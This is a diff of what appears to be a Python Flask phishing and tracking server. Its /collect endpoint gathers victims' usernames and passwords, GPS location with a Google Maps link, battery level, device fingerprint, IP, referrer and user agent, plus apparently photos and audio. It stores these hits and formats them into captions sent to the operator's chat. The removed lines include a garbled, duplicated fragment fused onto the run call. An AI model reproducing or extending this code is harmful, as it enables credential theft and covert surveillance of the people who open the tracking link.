@@ -33,7 +33,6 @@ def db():
     return con
 
 def q(sql, args=(), one=False):
-    """Ek connection kholo, chalao, commit karo, band karo."""
     con = db()
     try:
         cur = con.execute(sql, args)
@@ -169,8 +168,8 @@ def build_caption(row, creds, info, ip, geo):
          f"<b>Pass:</b> <code>{esc(creds.get('pass'))}</code>", ""]
 
     if geo:
-        L.append(f"<b>Location:</b> {geo['lat']:.6f}, {geo['lon']:.6f} (±{esc(geo.get('acc'))})\n"
-                 f"<a href=\"https://www.google.com/maps?q={geo['lat']},{geo['lon']}\">▶ Google Maps</a>")
+        L.append(f"<b>Location:</b> {geo['lat']:.6f}, {geo['lon']:.6f} (±{esc(geo.get('acc'))})")
+        L.append(f"<a href=\"https://www.google.com/maps?q={geo['lat']},{geo['lon']}\">▶ Google Maps</a>")
         if geo.get("city"):
             L.append(f"<b>Area:</b> {esc(geo.get('city'))}, {esc(geo.get('region'))}, {esc(geo.get('country'))}")
         if geo.get("isp"):
@@ -180,20 +179,23 @@ def build_caption(row, creds, info, ip, geo):
 
     b = info.get("battery")
     if isinstance(b, dict):
-        L.append(f"<b>Battery:</b> {esc(b.get('level'))}% {'⚡ charging' if b.get('charging') else '🔋'}")
+        chg = "⚡ charging" if b.get("charging") else "🔋"
+        L.append(f"<b>Battery:</b> {esc(b.get('level'))}% {chg}")
     else:
         L.append(f"<b>Battery:</b> {esc(b or 'unknown')}")
 
-    L += ["",
-        f"<b>Device:</b> {esc(info.get('uaModel') or info.get('platform'))}",
-        f"<b>Platform:</b> {esc(info.get('platform'))} {esc(info.get('uaPlatformVersion') or '')}",
-        f"<b>Screen:</b> {esc(info.get('screen'))} | {esc(info.get('viewport'))} | DPR {esc(info.get('dpr'))}",
-        f"<b>Cores:</b> {esc(info.get('cores'))} | <b>RAM:</b> {esc(info.get('memoryGB'))}GB | <b>Touch:</b> {esc(info.get('touch'))}",
-        f"<b>Lang:</b> {esc(info.get('language'))} | <b>TZ:</b> {esc(info.get('timezone'))}",
-        f"<b>IP:</b> <code>{esc(ip)}</code>",
-        f"<b>Ref:</b> {esc(info.get('referrer'))}",
-        f"<b>Token:</b> <code>{esc(row['token'])}</code>", "",
-        f"<b>UA:</b> <code>{esc(info.get('userAgent'))}</code>"]
+    L.append("")
+    L.append(f"<b>Device:</b> {esc(info.get('uaModel') or info.get('platform'))}")
+    L.append(f"<b>Platform:</b> {esc(info.get('platform'))} {esc(info.get('uaPlatformVersion') or '')}")
+    L.append(f"<b>Screen:</b> {esc(info.get('screen'))} | {esc(info.get('viewport'))}")
+    L.append(f"<b>DPR:</b> {esc(info.get('dpr'))} | <b>Touch:</b> {esc(info.get('touch'))}")
+    L.append(f"<b>Cores:</b> {esc(info.get('cores'))} | <b>RAM:</b> {esc(info.get('memoryGB'))}GB")
+    L.append(f"<b>Lang:</b> {esc(info.get('language'))} | <b>TZ:</b> {esc(info.get('timezone'))}")
+    L.append(f"<b>IP:</b> <code>{esc(ip)}</code>")
+    L.append(f"<b>Ref:</b> {esc(info.get('referrer'))}")
+    L.append(f"<b>Token:</b> <code>{esc(row['token'])}</code>")
+    L.append("")
+    L.append(f"<b>UA:</b> <code>{esc(info.get('userAgent'))}</code>")
     return "\n".join(L)[:1020]
 
 @app.post("/collect")
@@ -283,20 +285,5 @@ def keep_alive():
 if __name__ == "__main__":
     threading.Thread(target=poll_loop, daemon=True).start()
     threading.Thread(target=keep_alive, daemon=True).start()
-    app.run(host="0.0.0.0", port=int(os.environ.get("PORT", "10000")), threaded=True)p()
-    geo = p.get("geo") or ip_geo(ip)
-    if geo:
-        geo = dict(geo); geo["acc"] = geo.get("acc") or "GPS"
-
-    caption = build_caption(row, creds, info, ip, geo)
-    with db() as con:
-        con.execute("INSERT INTO hits(token,ts,ip,data) VALUES(?,?,?,?)",
-                    (token, time.time(), ip, str(p)[:4000]))
-
-    chat_id = row["chat_id"]
-    ph, au = p.get("photo"), p.get("audio")
-
-    if __name__ == "__main__":
-    threading.Thread(target=poll_loop, daemon=True).start()
-    threading.Thread(target=keep_alive, daemon=True).start()
-    app.run(host="0.0.0.0", port=int(os.environ.get("PORT", "10000")), threaded=True)
+    port = int(os.environ.get("PORT", "10000"))
+    app.run(host="0.0.0.0", port=port, threaded=True)
